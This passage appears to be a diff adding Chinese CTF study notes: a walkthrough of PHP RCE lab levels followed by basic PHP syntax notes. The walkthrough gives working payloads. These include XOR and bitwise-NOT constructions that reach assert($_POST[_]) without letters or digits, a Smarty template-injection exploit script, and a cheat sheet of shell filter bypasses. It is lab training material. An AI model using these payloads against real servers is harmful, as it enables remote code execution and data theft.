+<pre><code class="language-php">?code=(~%8C%86%8C%8B%9A%92)((~%99%9E%8D%9B)((~%9A%87%8A%8D%99%8A%95%8B)((~%8C%9A%8C%9B%9A%8D%9E)((~%99%9E%87%99%8D%9B%8A)(~%D7%D5))))));
+# 相当于 show_source(end(scandir(getcwd())));
+</code></pre>
+<h3>取反原理</h3>
+<p>PHP 中：
+- 字符 'A' (ASCII 65) 取反：<code>~'A'</code> → 字符 chr(255 - 65) = chr(190)
+- 对整个字符串取反：<code>~"ABC"</code> → 每个字符逐个取反
+- 两次取反恢复原值：<code>~~"ABC"</code> = <code>"ABC"</code></p>
+<p>所以攻击流程是：
+1. 先设计好要执行的函数调用链
+2. 每个函数名用 <code>~</code> 包裹
+3. 由于 <code>~</code> 后的结果是不可打印字符串，用 URL 编码传递</p>
+<hr />
+<h2><a id="level-26"></a>Level 26 — 无字母数字的代码执行</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+highlight_file(__FILE__);
+
+isset($_POST['code']) ? $code = $_POST['code'] : $code = null;
+
+if(preg_match(&quot;/[a-z0-9]/is&quot;, $code)){    # 过滤所有大小写字母和数字
+    die(&quot;WAF!&quot;);
+} else {
+    echo &quot;Your Payload's Length : &quot;.strlen($code).&quot;&lt;br&gt;&quot;;
+    eval($code);
+}
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>最严格的限制：禁止 <code>a-z</code>, <code>A-Z</code>, <code>0-9</code>（<code>i</code> 修饰符使大小写不敏感）。可用字符包括：大写字母（被滤..等等，所有字母都被滤了）、特殊符号 <code>$</code>, <code>_</code>, <code>(</code>, <code>)</code>, <code>^</code>, <code>~</code>, <code>!</code>, <code>%</code>, <code>+</code>, <code>-</code>, <code>*</code>, <code>/</code>, <code>[</code>, <code>]</code>, <code>{</code>, <code>}</code>, <code>|</code>, <code>&amp;</code>, <code>@</code> 等。</p>
+<h3>解题方法</h3>
+<h4>方法一：异或 (XOR)</h4>
+<p>PHP 中两个字符串可以逐字符异或：</p>
+<pre><code class="language-php">$_ = ('%01'^'`').('%13'^'`').('%13'^'`').('%05'^'`').('%12'^'`').('%14'^'`');
+// 结果: &quot;assert&quot;
+print($_);   // 输出 &quot;assert&quot;
+</code></pre>
+<p><strong>原理：</strong>
+- <code>%01</code> (SOH) XOR <code>`</code> (0x60) = 0x61 = 'a'
+- <code>%13</code> (DC3) XOR <code>`</code> = 0x73 = 's'
+- <code>%05</code> (ENQ) XOR <code>`</code> = 0x65 = 'e'
+- <code>%12</code> (DC2) XOR <code>`</code> = 0x72 = 'r'
+- <code>%14</code> (DC4) XOR <code>`</code> = 0x74 = 't'</p>
+<p><strong>完整 payload：</strong></p>
+<pre><code class="language-php">$_=('%01'^'`').('%13'^'`').('%13'^'`').('%05'^'`').('%12'^'`').('%14'^'`');  // &quot;assert&quot;
+$__='_'.('%0D'^']').('%2F'^'`').('%0E'^']').('%09'^']');       // &quot;_POST&quot;
+$___=$$__;                                                       // $_POST
+$_($___[_]);                                                     // assert($_POST[_])
+</code></pre>
+<p>POST 提交：</p>
+<pre><code>_=system('cat /flag')
+</code></pre>
+<h4>方法二：取反</h4>
+<p>利用 <code>~</code> 运算符取反：</p>
+<pre><code class="language-php">$_ = ~&quot;%9e%8c%8c%9a%8d%8b&quot;;   // ~(取反) = &quot;assert&quot;
+$__ = ~&quot;%a0%af%b0%ac%ab&quot;;      // ~(取反) = &quot;_POST&quot;
+$___ = $$__;                    // $_POST
+$_($___[_]);                    // assert($_POST[_])
+</code></pre>
+<p><strong>URL 编码解码过程：</strong>
+- <code>%9e</code> → 字符 chr(0x9e)，取反 → chr(255-0x9e) = chr(97) = 'a'
+- <code>%8c</code> → 字符 chr(0x8c)，取反 → chr(255-0x8c) = chr(115) = 's'
+- <code>%8c</code> → 's'
+- <code>%9a</code> → chr(0x9a)，取反 → chr(255-0x9a) = chr(101) = 'e'
+- <code>%8d</code> → chr(0x8d)，取反 → chr(255-0x8d) = chr(114) = 'r'
+- <code>%8b</code> → chr(0x8b)，取反 → chr(255-0x8b) = chr(116) = 't'</p>
+<h4>方法三：PHP 自增（无数字无字母）</h4>
+<p>与 Level 23 相同，从 <code>[]</code> → <code>"Array"</code> → <code>"A"</code> 开始，通过自增构造所有字符。</p>
+<hr />
+<h2><a id="level-27"></a>Level 27 — Smarty 模板注入 (SSTI → RCE)</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+require 'vendor/autoload.php';
+use Smarty\Smarty;
+$smarty = new Smarty();
+
+if (isset($_GET['page']) &amp;&amp; gettype($_GET['page']) === 'string') {
+    $file_path = &quot;file://&quot; . getcwd() . &quot;/pages/&quot; . $_GET['page'];
+    $smarty-&gt;display($file_path);    // 模板引擎渲染
+} else {
+    header('Location: /?page=home');
+};
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>来自 idekCTF 2024 的题目。</p>
+<p><strong>关键漏洞点：</strong>
+1. <code>$_GET['page']</code> 直接拼接到 <code>file://</code> 路径中，没有过滤路径穿越 <code>../</code>
+2. <code>$smarty-&gt;display()</code> 会将模板文件编译为 PHP 并缓存到 <code>templates_c/</code> 目录
+3. 编译后的文件名使用路径的 SHA1 哈希生成，可预测
+4. 如果传入的路径构造得当，可以在模板名称中注入 Smarty 语法，进而触发 PHP 代码执行</p>
+<h3>解题方法</h3>
+<p><strong>Step 1：构造恶意的 <code>page</code> 参数</strong></p>
+<pre><code class="language-python"># 使用 {Closure::fromCallable(system)-&gt;__invoke(&quot;cat /flag-*&quot;)}
+target_file = '../{Closure::fromCallable(system)-&gt;__invoke(&quot;cat /flag-*&quot;)}/../../pages/about'
+</code></pre>
+<p>这里利用了：
+- <code>../</code> 路径穿越
+- <code>{...}</code> Smarty 模板语法（PHP 的 Closure 类调用）
+- <code>Closure::fromCallable(system)</code> 将 PHP 的 <code>system</code> 函数转换为闭包
+- <code>-&gt;__invoke("cat /flag-*")</code> 调用闭包执行命令</p>
+<p><strong>Step 2：计算编译后的缓存文件路径</strong></p>
+<pre><code class="language-python">import hashlib
+
+cwd = '/app'
+filehash = hashlib.sha1(
+    f&quot;//{cwd}/pages/{target_file}{cwd}/templates/&quot;.encode()
+)
+template_c_file = filehash.hexdigest() + &quot;_0.file_&quot; + target_file.split(&quot;/&quot;)[-1] + &quot;.php&quot;
+template_c_file_path = &quot;../templates_c/&quot; + template_c_file
+</code></pre>
+<p>Smarty 的缓存文件名规则：<code>SHA1(模板文件完整路径 + 模板目录路径) + 后缀</code>，这个哈希值攻击者可以计算出来。</p>
+<p><strong>Step 3：触发漏洞</strong></p>
+<pre><code class="language-python"># 第一次请求：触发 Smarty 编译并执行
+w1 = requests.get(URL + &quot;?page=&quot; + quote(target_file))
+
+# 第二次请求：访问编译后的 PHP 缓存文件
+w2 = requests.get(URL + &quot;?page=&quot; + template_c_file_path)
+print(w2.text)
+</code></pre>
+<h3>Smarty 模板注入详解</h3>
+<p>Smarty 是一个流行的 PHP 模板引擎。SSTI (Server-Side Template Injection) 漏洞的原理是：
+1. 用户输入被嵌入到模板表达式中
+2. 模板引擎将表达式解析为可执行代码
+3. 攻击者注入恶意模板语法，触发任意代码执行</p>
+<p><strong>Smarty 中常见的 RCE payload：</strong></p>
+<table>
+<thead>
+<tr>
+<th>Payload</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>{system('cat /flag')}</code></td>
+<td>直接调用 PHP 函数（如果未禁用）</td>
+</tr>
+<tr>
+<td><code>{$smarty.template_object-&gt;fetch('...')}</code></td>
+<td>利用 Smarty 对象方法</td>
+</tr>
+<tr>
+<td><code>{Closure::fromCallable(system)-&gt;__invoke('cmd')}</code></td>
+<td>利用 PHP 闭包（本题方法）</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="附录"></a>附录：速查表汇总</h2>
+<h3>A. Shell 特殊符号</h3>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>作用</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>&amp;&amp;</code></td>
+<td>逻辑与</td>
+<td><code>cmd1 &amp;&amp; cmd2</code></td>
+</tr>
+<tr>
+<td><code>\|\|</code></td>
+<td>逻辑或</td>
+<td><code>cmd1 \|\| cmd2</code></td>
+</tr>
+<tr>
+<td><code>\|</code></td>
+<td>管道</td>
+<td><code>cmd1 \| cmd2</code></td>
+</tr>
+<tr>
+<td><code>;</code></td>
+<td>命令分隔符</td>
+<td><code>cmd1; cmd2</code></td>
+</tr>
+<tr>
+<td><code>&amp;</code></td>
+<td>后台运行</td>
+<td><code>cmd1 &amp; cmd2</code></td>
+</tr>
+<tr>
+<td><code>`</code></td>
+<td>命令替换</td>
+<td><code>`cmd`</code></td>
+</tr>
+<tr>
+<td><code>$()</code></td>
+<td>命令替换</td>
+<td><code>$(cmd)</code></td>
+</tr>
+<tr>
+<td><code>&gt;</code></td>
+<td>覆盖重定向</td>
+<td><code>cmd &gt; file</code></td>
+</tr>
+<tr>
+<td><code>&lt;</code></td>
+<td>输入重定向</td>
+<td><code>cmd &lt; file</code></td>
+</tr>
+<tr>
+<td><code>&gt;&gt;</code></td>
+<td>追加重定向</td>
+<td><code>cmd &gt;&gt; file</code></td>
+</tr>
+<tr>
+<td><code>&lt;&lt;&lt;</code></td>
+<td>Here String</td>
+<td><code>cmd &lt;&lt;&lt; "string"</code></td>
+</tr>
+<tr>
+<td><code>&lt;&lt;</code></td>
+<td>Here Document</td>
+<td><code>cmd &lt;&lt; EOF</code></td>
+</tr>
+<tr>
+<td><code>\</code></td>
+<td>转义/换行</td>
+<td><code>l\ s</code> → <code>ls</code></td>
+</tr>
+</tbody>
+</table>
+<h3>B. 绕过方法速查</h3>
+<table>
+<thead>
+<tr>
+<th>绕过目标</th>
+<th>技巧</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>关键词过滤</strong></td>
+<td>引号空字符</td>
+<td><code>cat /f''lag</code></td>
+</tr>
+<tr>
+<td></td>
+<td>通配符</td>
+<td><code>cat /f*</code> <code>/???/?a?</code></td>
+</tr>
+<tr>
+<td></td>
+<td>反斜杠</td>
+<td><code>ca\t /fla\g</code></td>
+</tr>
+<tr>
+<td></td>
+<td>变量拼接</td>
+<td><code>a=c;b=at;$a$b /f*</code></td>
+</tr>
+<tr>
+<td></td>
+<td>编码</td>
+<td><code>echo Y2F01C9mbGFn \| base64 -d \| bash</code></td>
+</tr>
+<tr>
+<td><strong>空格过滤</strong></td>
+<td><code>$IFS</code></td>
+<td><code>cat${IFS}/flag</code></td>
+</tr>
+<tr>
+<td></td>
+<td>TAB <code>%09</code></td>
+<td><code>cat%09/flag</code></td>
+</tr>
+<tr>
+<td></td>
+<td>重定向 <code>&lt;</code></td>
+<td><code>cat&lt;/flag</code></td>
+</tr>
+<tr>
+<td></td>
+<td><code>{}</code>（bash）</td>
+<td><code>{cat,/flag}</code></td>
+</tr>
+<tr>
+<td><strong>字母过滤</strong></td>
+<td>八进制</td>
+<td><code>$'\143\141\164'</code></td>
+</tr>
+<tr>
+<td></td>
+<td>二进制替换</td>
+<td><code>$((2#binary))</code></td>
+</tr>
+<tr>
+<td></td>
+<td>取反</td>
+<td><code>$((~$(...)))</code></td>
+</tr>
+<tr>
+<td><strong>斜杠 <code>/</code> 过滤</strong></td>
+<td>HOME 截取</td>
+<td><code>${HOME:0:1}</code></td>
+</tr>
+<tr>
+<td></td>
+<td>tr 映射</td>
+<td><code>$(echo . \| tr '!-0' '"-1')</code></td>
+</tr>
+<tr>
+<td><strong>长度限制</strong></td>
+<td>文件聚合</td>
+<td><code>&gt;a; ls -t&gt;a; sh a</code></td>
+</tr>
+<tr>
+<td></td>
+<td>反斜杠拼接</td>
+<td><code>l\</code> → <code>s\</code> → 合并为 <code>ls</code></td>
+</tr>
+</tbody>
+</table>
+<h3>C. PHP 代码执行函数 (12个)</h3>
+<p><code>eval()</code> · <code>assert()</code> · <code>call_user_func()</code> · <code>create_function()</code> · <code>array_map()</code> · <code>array_filter()</code> · <code>call_user_func_array()</code> · <code>usort()</code> · <code>array_reduce()</code> · <code>preg_replace(/e)</code> · <code>ob_start()</code> · <code>${}</code></p>
+<h3>D. PHP 命令执行函数 (6个)</h3>
+<p><code>system()</code> · <code>exec()</code> · <code>shell_exec()</code> · <code>passthru()</code> · <code>popen()</code> · 反引号 <code>`</code></p>
+<h3>E. 常用 Linux 读文件命令</h3>
+<p><code>cat</code> · <code>tac</code> · <code>more</code> · <code>less</code> · <code>head</code> · <code>tail</code> · <code>nl</code> · <code>sort</code> · <code>od</code> · <code>rev</code> · <code>uniq</code> · <code>base64</code> · <code>xxd</code> · <code>file -f</code></p>
+<h3>F. PHP 无参 RCE 关键函数</h3>
+<table>
+<thead>
+<tr>
+<th>类别</th>
+<th>函数</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>获取当前目录</td>
+<td><code>getcwd()</code>, <code>localeconv()</code> + <code>current()</code>, <code>dirname()</code></td>
+</tr>
+<tr>
+<td>目录扫描</td>
+<td><code>scandir()</code></td>
+</tr>
+<tr>
+<td>数组操作</td>
+<td><code>array_reverse()</code>, <code>array_flip()</code>, <code>array_rand()</code>, <code>next()</code>, <code>pos()</code>, <code>end()</code></td>
+</tr>
+<tr>
+<td>外部数据</td>
+<td><code>getallheaders()</code>, <code>session_id()</code>, <code>get_defined_vars()</code></td>
+</tr>
+<tr>
+<td>文件读取</td>
+<td><code>show_source()</code>, <code>readfile()</code>, <code>highlight_file()</code>, <code>file_get_contents()</code>, <code>readgzfile()</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>参考资源</h2>
+<ul>
+<li><a href="https://github.com/ProbiusOfficial/RCE-labs">RCE-labs GitHub</a></li>
+<li><a href="https://xz.aliyun.com/news/13873">先知社区 - RCE 宝典</a></li>
+<li><a href="https://dqgom7v7dl.feishu.cn/docx/YM0wdvMX2okGjbxlfz1c9ArwnE4">CTFshow - RCE 极限大挑战</a></li>
+<li><a href="https://probiusofficial.github.io/bashFuck/">BashFuck 在线生成器</a></li>
+<li><a href="https://probiusofficial.github.io/PHP-inversion/">PHP-inversion 在线生成器</a></li>
+<li><a href="https://probiusofficial.github.io/PHP-FilterChain-Exploit/">PHP Filter Chain Exploit</a></li>
+<li><a href="https://www.leavesongs.com/PENETRATION/how-I-hack-bash-through-environment-injection.html">P神 - 环境变量注入执行任意命令</a></li>
+<li><a href="https://github.com/ProbiusOfficial/PHPinclude-labs">PHPinclude-labs (RFI 资源)</a></li>
+</ul>
+            </div>
+        </section>
+        <section id="src-2">
+            <h2 class="board-src-title">PHP 基础语法笔记</h2>
+            <p class="board-src-note">变量、数组、超全局变量、函数与类型比较</p>
+            <div class="content md-body">
+<h1>变量</h1>
+<h2>作用域</h2>
+<p>golbal</p>
+<p>在所有函数外部定义的变量，拥有<strong>==全局作用域==</strong>，全局变量可以被脚本中的任何部分访问，要在一个<strong>函数中</strong>访问一个全局变量，需要使用 <strong>==global 关键字==</strong>。</p>
+<p>static</p>
+<p>当一个函数完成时，它的所有变量通常都会被删除。使用<strong>==static关键字==</strong>使局部变量不要被删除。</p>
+<pre><code class="language-php">&lt;?php
+function myTest()
+{
+    static $x=0;
+    echo $x;
+    $x++;
+    echo PHP_EOL;    // 换行符
+}
+
+myTest();
+myTest();
+myTest();
+?&gt;
+</code></pre>
+<h2>echo 和print</h2>
+<ul>
+<li>echo - 可以输出<strong>一个或多个</strong>字符串</li>
+<li>print - 只允许输出<strong>一个字符串</strong>，<strong>返回值总为 1</strong></li>
+</ul>
+<h1>EOF</h1>
+<pre><code class="language-php">&lt;?php
+$name=&quot;runoob&quot;;
+$a= &lt;&lt;&lt;EOF
+        &quot;abc&quot;$name
+        &quot;123&quot;
+EOF;
+// 结束需要独立一行且前后不能空格
+echo $a;
+?&gt;
+</code></pre>
+<p>作用是定义字符串，用<strong>单引号和双引号</strong>时，<strong>==不用加转义字符==</strong></p>
+<p>变量<strong>不需要</strong>用连接符 <strong>.</strong> 或 <strong>,</strong> 来拼接。（直接echo 需要）。</p>
+<h1>数据类型</h1>
+<h2>全局变量和局部变量</h2>
+<pre><code class="language-php">&lt;?php
+$x=5; // 全局变量
+
+function myTest()
+{
+    $y=10; // 局部变量
+    echo &quot;&lt;p&gt;测试函数内变量:&lt;p&gt;&quot;;
+    echo &quot;变量 x 为: $x&quot;;
+    echo &quot;&lt;br&gt;&quot;;
+    echo &quot;变量 y 为: $y&quot;;
+} 
+
+myTest();
+
+echo &quot;&lt;p&gt;测试函数外变量:&lt;p&gt;&quot;;
+echo &quot;变量 x 为: $x&quot;;
+echo &quot;&lt;br&gt;&quot;;
+echo &quot;变量 y 为: $y&quot;;
+?&gt;
+//当我们调用myTest()函数并输出两个变量的值, 函数将会输出局部变量 $y 的值，但是不能输出 $x 的值，因为 $x 变量在函数外定义，无法在函数内使用，如果要在一个函数中访问一个全局变量，需要使用 global 关键字。 然后我们在myTest()函数外输出两个变量的值，函数将会输出全局变量 $x 的值，但是不能输出 $y 的值，因为 $y 变量在函数中定义，属于局部变量。
+</code></pre>
+<h3>global()</h3>
+<pre><code class="language-php">&lt;?php
+$x=5;
+$y=10;
+
+function myTest()
+{
+    global $x,$y;
+    $y=$x+$y;
+}
+
+myTest();
+echo $y; // 输出 15
+?&gt;
+//关键字用于函数内访问全局变量。
+//在函数内调用函数外定义的全局变量，我们需要在函数中的变量前加上 global 关键字
+&lt;?php
+$x=5;
+$y=10;
+
+function myTest()
+{
+    $GLOBALS['y']=$GLOBALS['x']+$GLOBALS['y'];
+} 
+
+myTest();
+echo $y;
+?&gt;
+//PHP 将所有全局变量存储在一个名为 $GLOBALS[index] 的数组中。
+//index 保存变量的名称。这个数组可以在函数内部访问，也可以直接用来更新全局变量。    
+</code></pre>
+<h3>static()</h3>
+<pre><code class="language-php">&lt;?php
+function myTest()
+{
+    static $x=0;
+    echo $x;
+    $x++;
+    echo PHP_EOL;    // 换行符
+}
+
+myTest();
+myTest();
+myTest();
+?&gt;
+//输出结果为1，2，3
+//当一个函数完成时，它的所有变量通常都会被删除。为了不让某些局部变量被删除，在第一次声明变量时用static
+&lt;?php
+function myTest($x)
+{
+    echo $x;
+}
+myTest(5);
+?&gt;
+//输出结果为5
+//参数是通过调用代码将值传递给函数的局部变量。
+//参数是在参数列表中声明的，作为函数声明的一部分.
+</code></pre>
+<h2>整形</h2>
+<p>可以用3种格式来指定：十进制， 十六进制（ 以 <strong>0x 为前缀</strong>）或八进制（<strong>前缀为 0</strong>）。</p>
+<h3>var_dum()</h3>
+<p><code>var_dum()</code>可以返回<strong>变量的类型和值</strong></p>
+<pre><code class="language-php">&lt;?php 
+$x = 5985;
+var_dump($x);
+echo &quot;&lt;br&gt;&quot;; 
+$x = -345; // 负数 
+var_dump($x);
+echo &quot;&lt;br&gt;&quot;; 
+$x = 0x8C; // 十六进制数
+var_dump($x);
+echo &quot;&lt;br&gt;&quot;;
+$x = 047; // 八进制数
+var_dump($x);
+?&gt;
+//int(5985)
+//int(-345)
+//int(140)
+//int(39)
+</code></pre>
+<h2>数组</h2>
+<pre><code class="language-php">&lt;?php
+$cars=array(&quot;Volvo&quot;,&quot;BMW&quot;,&quot;TOtota&quot;);
+var_dump($cars);
+?&gt;
+array(3) {
+  [0]=&gt;
+  string(5) &quot;Volvo&quot;
+  [1]=&gt;
+  string(3) &quot;BMW&quot;
+  [2]=&gt;
+  string(6) &quot;TOtota&quot;
+}
+</code></pre>
+<h2>对象</h2>
+<pre><code class="language-php">&lt;?php
+class Car
+{
+  var $color;
+  function __construct($color=&quot;green&quot;) {
+    $this-&gt;color = $color;
+  }
+  function what_color() {
+    return $this-&gt;color;
+  }
+}
+?&gt;
+</code></pre>
+<h2>资源类型</h2>
+<pre><code class="language-php">get_resource_type(resource $handle): string
+</code></pre>
+<p><code>get_resource_type()</code>可以返回资源类型</p>
+<h2>类型比较</h2>
+<ul>
+<li>松散比较：使用两个等号 <strong>==</strong> 比较，<strong>只比较值</strong>，不比较类型。</li>
+<li>严格比较：用三个等号 <strong>===</strong> 比较，<strong>除了比较值</strong>，<strong>也比较类型</strong>。</li>
+</ul>
+<h2>组合比较符</h2>
+<pre><code class="language-php">$c = $a &lt;=&gt; $b;
+</code></pre>
+<ul>
+<li>如果 <strong>$a &gt; $b</strong>, 则 <strong>$c</strong> 的值为 <strong>1</strong>。</li>
+<li>如果 <strong>$a == $b</strong>, 则 <strong>$c</strong> 的值为 <strong>0</strong>。</li>
+<li>如果 <strong>$a &lt; $b</strong>, 则 <strong>$c</strong> 的值为 <strong>-1</strong>。</li>
+</ul>
+<h2>常量</h2>
+<p>通过<code>define()</code>定义</p>
+<pre><code class="language-php">define(&quot;GREETING&quot;, &quot;欢迎访问 Runoob.com&quot;, true);
+</code></pre>
+<p>第一个参数是<strong>变量名</strong>，第二个参数是变量<strong>值</strong>，都是<strong>必须的</strong>。</p>
+<p>第三个参数是控制<strong>变量名大小写是否敏感</strong>。<strong>不是必须的</strong>。</p>
+<p>还可以通过const来定义</p>
+<pre><code class="language-php">const SITE_URL = &quot;https://www.runoob.com&quot;;
+echo SITE_URL; // 输出 &quot;https://www.runoob.com&quot;
+</code></pre>
+<h3>常量数组</h3>
+<pre><code class="language-php">define(&quot;FRUITS&quot;, [
+    &quot;Apple&quot;,
+    &quot;Banana&quot;,
+    &quot;Orange&quot;
+]);
+
+echo FRUITS[0]; // 输出 &quot;Apple&quot;
+</code></pre>
+<p>或者用const</p>
+<pre><code class="language-php">const COLORS = [
+    &quot;Red&quot;,
+    &quot;Green&quot;,
+    &quot;Blue&quot;
+];
+
+echo COLORS[1]; // 输出 &quot;Green&quot;
+</code></pre>
+<h2>字符串</h2>
+<h3><strong>并置运算符</strong></h3>
+<p><code>.</code>用于连接字符串</p>
+<pre><code class="language-php">&lt;?php
+$txt1=&quot;Hello world!&quot;;
+$txt2=&quot;What a nice day!&quot;;
+echo $txt1 . &quot; &quot; . $txt2;
+?&gt;
+</code></pre>
+<h3>PHP strlen() 函数</h3>
+<pre><code class="language-php">&lt;?php
+echo strlen(&quot;Hello world!&quot;);
+?&gt;
+</code></pre>
+<p>返回字<strong>符串的长度</strong></p>
+<h3>PHP strpos() 函数</h3>
+<pre><code class="language-php">&lt;?php
+echo strpos(&quot;Hello world!&quot;,&quot;world&quot;);
+?&gt;
+</code></pre>
+<p>返回要查找的字符串的<strong>第一个位置</strong>，若没有则返回<strong>fasle</strong></p>
+<h1>运算符</h1>
+<table>
+<thead>
+<tr>
+<th>-x</th>
+<th>设置负数</th>
+<th>取 x 的相反符号</th>
+<th><code>&lt;?php $x = 2; echo -$x; ?&gt;</code></th>
+<th>-2</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>~x</td>
+<td>取反</td>
+<td>x 取反，按二进制位进行"取反"运算。运算规则：<code>~1=-2;    ~0=-1;</code></td>
+<td><code>&lt;?php $x = 2; echo ~$x; ?&gt;</code></td>
+<td>-3</td>
+</tr>
+<tr>
+<td>a . b</td>
+<td>并置</td>
+<td>连接两个字符串</td>
+<td>"Hi" . "Ha"</td>
+<td>HiHa</td>
+</tr>
+</tbody>
+</table>
+<h2>intdiv()</h2>
+<p>该函数返回值为<strong>第一个参数除于第二个参数的值并取整</strong>（向下取整）</p>
+<h2>不等于</h2>
+<p>可以用<code>!=</code>    也可以用<code>&lt;&gt;</code></p>
+<h2>数组运算符</h2>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">运算符</th>
+<th style="text-align: left;">名称</th>
+<th style="text-align: left;">描述</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;">x + y</td>
+<td style="text-align: left;">集合</td>
+<td style="text-align: left;">x 和 y 的集合</td>
+</tr>
+<tr>
+<td style="text-align: left;">x == y</td>
+<td style="text-align: left;">相等</td>
+<td style="text-align: left;">如果 x 和 y 具有相同的键/值对，则返回 true</td>
+</tr>
+<tr>
+<td style="text-align: left;">x === y</td>
+<td style="text-align: left;">恒等</td>
+<td style="text-align: left;">如果 x 和 y 具有相同的键/值对，且顺序相同类型相同，则返回 true</td>
+</tr>
+<tr>
+<td style="text-align: left;">x != y</td>
+<td style="text-align: left;">不相等</td>
+<td style="text-align: left;">如果 x 不等于 y，则返回 true</td>
+</tr>
+<tr>
+<td style="text-align: left;">x &lt;&gt; y</td>
+<td style="text-align: left;">不相等</td>
+<td style="text-align: left;">如果 x 不等于 y，则返回 true</td>
+</tr>
+<tr>
+<td style="text-align: left;">x !== y</td>
+<td style="text-align: left;">不恒等</td>
+<td style="text-align: left;">如果 x 不等于 y，则返回 true</td>
+</tr>
+</tbody>
+</table>
+<h2>@运算符</h2>
+<p><code>@eval()</code>  抑制代码的<strong>错误信息</strong></p>
+<h1>数组</h1>
+<h2>获取数组的长度</h2>
+<p>count函数</p>
+<p>统计数组中<strong>==元素的个数==</strong></p>
+<pre><code class="language-php">&lt;?php
+$cars=array(&quot;Volvo&quot;,&quot;BMW&quot;,&quot;Toyota&quot;);
+echo count($cars);
+?&gt;
+</code></pre>
+<h2>关联数组</h2>
+<p>带有<strong>指定的键</strong>的数组，<strong>每个键关联一个值</strong></p>
+<pre><code class="language-php">$age=array(&quot;Peter&quot;=&gt;&quot;35&quot;,&quot;Ben&quot;=&gt;&quot;37&quot;,&quot;Joe&quot;=&gt;&quot;43&quot;);
+
+$age['Peter']=&quot;35&quot;;
+$age['Ben']=&quot;37&quot;;
+$age['Joe']=&quot;43&quot;;
+</code></pre>
+<p>两种方法都行</p>
+<pre><code class="language-php">&lt;?php
+$age=array(&quot;Peter&quot;=&gt;&quot;35&quot;,&quot;Ben&quot;=&gt;&quot;37&quot;,&quot;Joe&quot;=&gt;&quot;43&quot;);
+echo &quot;Peter is &quot; . $age['Peter'] . &quot; years old.&quot;;
+?&gt;
+</code></pre>
+<p>使用键的方法</p>
+<h3>遍历关联数组</h3>
+<pre><code class="language-php">&lt;?php
+$age=array(&quot;Peter&quot;=&gt;&quot;35&quot;,&quot;Ben&quot;=&gt;&quot;37&quot;,&quot;Joe&quot;=&gt;&quot;43&quot;);
+
+foreach($age as $x=&gt;$x_value)
+{
+    echo &quot;Key=&quot; . $x . &quot;, Value=&quot; . $x_value;
+    echo &quot;&lt;br&gt;&quot;;
+}
+?&gt;
+</code></pre>
+<p>用<strong>foreach循环</strong></p>
+<h2>数组排序</h2>
+<ul>
+<li>sort() - 对数组进行<strong>升序</strong>排列</li>
+<li>rsort() - 对数组进行<strong>降序</strong>排列</li>
+<li>asort() - 根据关联数组的<strong>值</strong>，对数组进行<strong>升序</strong>排列</li>
+<li>ksort() - 根据关联数组的<strong>键</strong>，对数组进行<strong>升序</strong>排列</li>
+<li>arsort() - 根据关联数组的<strong>值</strong>，对数组进行<strong>降序</strong>排列</li>
+<li>krsort() - 根据关联数组的<strong>键</strong>，对数组进行<strong>降序</strong>排列</li>
+</ul>
+<pre><code class="language-php">&lt;?php
+$cars=array(&quot;Volvo&quot;,&quot;BMW&quot;,&quot;Toyota&quot;);
+sort($cars);
+?&gt;
+</code></pre>
+<h2>超级全局变量</h2>
+<p>$GLOBALS 是一个包含了<strong>全部变量</strong>的全局组合数组。<strong>变量的名字就是数组的键</strong>。</p>
+<pre><code class="language-php">&lt;?php 
+$x = 75; 
+$y = 25;
+
+function addition() 
+{ 
+    $GLOBALS['z'] = $GLOBALS['x'] + $GLOBALS['y']; 
+}
+
+addition(); 
+echo $z; 
+?&gt;
+</code></pre>
+<p>可以通过<strong>==$GLOBALS['x']==</strong>访问变量x</p>
+<h2>PHP $_SERVER</h2>
+<p>$_SERVER 是一个包含了诸如<strong>头信息</strong>(header)、<strong>路径</strong>(path)、以及<strong>脚本位置</strong>(script locations)等等信息的数组。</p>
+<h2>PHP $_REQUEST</h2>
+<p>PHP $_REQUEST 用于收集HTML表单提交的<strong>数据</strong>。</p>
+<pre><code class="language-php">&lt;html&gt;
+&lt;body&gt;
+
+&lt;form method=&quot;post&quot; action=&quot;&lt;?php echo $_SERVER['PHP_SELF'];?&gt;&quot;&gt;
+Name: &lt;input type=&quot;text&quot; name=&quot;fname&quot;&gt;
+&lt;input type=&quot;submit&quot;&gt;
+&lt;/form&gt;
+
+&lt;?php 
+$name = $_REQUEST['fname']; 
+echo $name; 
+?&gt;
+
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>收集表单数据</p>
+<p><strong>$REQUEST</strong> <strong>是一个==超全局数组==</strong>，它默认包含了 <strong>$GET</strong>, <strong>$_POST</strong> 和 <strong>$_COOKIE</strong> 中的数据</p>
+<h2>PHP $_GET</h2>
+<h2>PHP $_POST</h2>
+<p>这两个和上面的那个效果是一样的，只是分别接受<strong>==get方法==</strong>，和<strong>==post方法==</strong>传来的参数。</p>
+<h1>foreach 循环</h1>
+<p>foreach循环用于<strong>遍历数组</strong></p>
+<p>有一下两种形式</p>
+<pre><code class="language-php">foreach ($array as $value)
+{
+    要执行代码;
+}
+</code></pre>
+<p>每进行一次循环，当前数组元素的值就会被赋值给 $value 变量（<strong>数组指针会逐一地移动</strong>），在进行下一次循环时，可以看到数组中的下一个值。</p>
+<pre><code class="language-php">foreach ($array as $key =&gt; $value)
+{
+    要执行代码;
+}
+</code></pre>
+<p>每一次循环，当前数组元素的键与值就都会被赋值给 $key 和 $value 变量（数字指针会逐一地移动），在进行下一次循环时，可以看到数组中的下一个<strong>键与值</strong>。</p>
+<p>示例</p>
+<pre><code class="language-php">&lt;?php
+$x=array(1=&gt;&quot;Google&quot;, 2=&gt;&quot;Runoob&quot;, 3=&gt;&quot;Taobao&quot;);
+foreach ($x as $key =&gt; $value)
+{
